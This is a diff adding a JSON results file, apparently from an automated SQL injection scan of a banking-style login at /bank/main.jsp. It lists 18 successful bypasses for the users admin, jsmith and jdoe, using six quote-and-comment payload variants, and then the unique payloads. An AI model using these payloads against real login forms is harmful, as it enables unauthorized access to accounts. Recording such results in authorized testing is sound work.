@@ -1,0 +1,103 @@
+{
+ "total_tested": 202,
+ "wins": [
+  {
+   "user": "admin",
+   "payload": "'--",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jsmith",
+   "payload": "'--",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jdoe",
+   "payload": "'--",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "admin",
+   "payload": " '--",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jsmith",
+   "payload": " '--",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jdoe",
+   "payload": " '--",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "admin",
+   "payload": "' --",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jsmith",
+   "payload": "' --",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jdoe",
+   "payload": "' --",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "admin",
+   "payload": "'-- ",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jsmith",
+   "payload": "'-- ",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jdoe",
+   "payload": "'-- ",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "admin",
+   "payload": "'--#",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jsmith",
+   "payload": "'--#",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jdoe",
+   "payload": "'--#",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "admin",
+   "payload": "'----",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jsmith",
+   "payload": "'----",
+   "loc": "/bank/main.jsp"
+  },
+  {
+   "user": "jdoe",
+   "payload": "'----",
+   "loc": "/bank/main.jsp"
+  }
+ ],
+ "unique_payloads": [
+  " '--",
+  "' --",
+  "'--",
+  "'-- ",
+  "'--#",
+  "'----"
+ ]
+}
